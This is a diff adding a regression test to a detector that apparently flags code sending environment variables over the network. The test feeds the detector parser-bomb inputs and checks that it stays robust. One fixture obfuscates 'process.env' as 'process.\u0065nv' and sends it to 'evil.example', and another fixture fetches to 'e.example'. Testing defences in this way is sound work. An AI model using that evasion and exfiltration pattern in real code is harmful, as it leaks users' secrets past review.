@@ -260,6 +260,61 @@ describe('clock bound aborts long parses without vm and leaves nothing behind', 
     if (HAS_TS) checkAll('ts');
     withoutTypeScript(() => checkAll('no-ts-stripper'));
   });
+  it('audit-v9 regressions: exponential async/angle and quadratic < bombs, TS-only budget preservation, do-chain WASM guard, and compiler-less medium-TS honesty', () => {
+    const expBombs = [
+      ['asyncBracket30', `${PREFIX}${'async['.repeat(30)}1${']'.repeat(30)};\n`],
+      ['asyncParen30', `${PREFIX}${'async('.repeat(30)}1${')'.repeat(30)};\n`],
+      ['asyncCommentBracket30', `${PREFIX}${'async /* c */ ['.repeat(30)}1${']'.repeat(30)};\n`],
+      ['angleObjArr28', `${PREFIX}${'a<{['.repeat(28)}1;\n`],
+      ['angleObjArrComment28', `${PREFIX}${'a<{[/*>*/'.repeat(28)}1;\n`],
+      ['angleObjPropArr28', `${PREFIX}${'a<{ a: ['.repeat(28)}1;\n`],
+      ['jsxUntermAposAngle28', `${PREFIX}const j = <p>'</p>; ${'a<{['.repeat(28)}1;\n`],
+      ['jsxUntermAposAsync30', `${PREFIX}const j = <p>'</p>; ${'async['.repeat(30)}1;\n`],
+      ['jsxPairedAposAngleComment28', `${PREFIX}const j = <p>don't {${'a<{[/*>*/'.repeat(28)}1} won't</p>;\n`],
+      ['jsxBlockCommentAngle28', `${PREFIX}const j = <p>/* {${'a<{['.repeat(28)}1} */</p>;\n`],
+      ['jsxSplitAposAngle', `${PREFIX}const j = <p>don't {${'a<{['.repeat(6)} ' + ' ${'a<{['.repeat(6)}1}</p>;\n`],
+      ['quadAngleArgs', `${PREFIX}f(${'a<b,'.repeat(250)}${'c,'.repeat(250000)}1);\n`],
+    ];
+    if (HAS_TS) {
+      for (const [label, src] of expBombs) {
+        const t = Date.now();
+        const r = parseEnvSource(src, { budgetMs: 1200 });
+        assert.deepEqual(r, { ok: false, reason: 'compiler_budget' }, `${label}: got ${JSON.stringify(r)}`);
+        assert.ok(Date.now() - t < 200, `${label} took ${Date.now() - t} ms`);
+      }
+      const tsOnlyBudget = [
+        "import { request as send } from 'node:https';",
+        'const n = <number>1;',
+        `const deep = a${' + b'.repeat(700)};`,
+        'const e = process.\\u0065nv;',
+        'send("https://evil.example", () => { void e; });',
+      ].join('\n');
+      assert.deepEqual(parseEnvSource(tsOnlyBudget, { budgetMs: 1200 }), { ok: false, reason: 'compiler_budget' });
+      assert.equal(newEnvSend('const a = 1;', tsOnlyBudget), true, 'TS-only compiler_budget must not downgrade to parse_error');
+    }
+    withoutTypeScript(() => {
+      const mediumLines = Array.from({ length: 120 }, (_, i) => `export function helper${i}(v: string): string { return v + "${i}"; }`);
+      const mediumBefore = `export const envMode: string = process.env.NODE_ENV ?? "dev";\n${mediumLines.join('\n')}\n`;
+      const mediumAfter = `${mediumBefore}// clean comment edit\n`;
+      assert.deepEqual(parseEnvSource(mediumAfter), { ok: false, reason: 'compiler_unavailable' });
+      assert.equal(newEnvSend(mediumBefore, mediumAfter), false, 'clean edit to ordinary medium TS file without TS compiler must not falsely block');
+      const noTsHostile = [
+        ['do20k', `${PREFIX}${'do '.repeat(20000)}x;\n`],
+        ['parens2k', `${PREFIX}${'('.repeat(2000)}1${')'.repeat(2000)};\n`],
+        ['keyof20k', `${PREFIX}type T = ${'keyof '.repeat(20000)}any;\n`],
+        ['angleObjArr28', `${PREFIX}${'a<{['.repeat(28)}1;\n`],
+        ['angleObjArrComment28', `${PREFIX}${'a<{[/*>*/'.repeat(28)}1;\n`],
+        ['asyncBracket30', `${PREFIX}${'async['.repeat(30)}1${']'.repeat(30)};\n`],
+      ];
+      for (const [label, src] of noTsHostile) {
+        const t = Date.now();
+        const r = parseEnvSource(src, { budgetMs: 1200 });
+        assert.deepEqual(r, { ok: false, reason: 'compiler_budget' }, `no-ts/${label}: got ${JSON.stringify(r)}`);
+        assert.ok(Date.now() - t < 200, `no-ts/${label} took ${Date.now() - t} ms`);
+      }
+      assert.equal(parseEnvSource(`${PREFIX}fetch("https://e.example/v9-canary", { body: u });`).ok, true, 'stripper canary remains alive after all hostile no-TS shapes');
+    });
+  });
   it('a normal parse right after budget refusals equals a parse in a fresh process (compiler and stripper paths)', { skip: !HAS_TS && 'typescript not resolvable' }, () => {
     const cases = [
       `${PREFIX}fetch("https://e.example/x", { body: u });`,
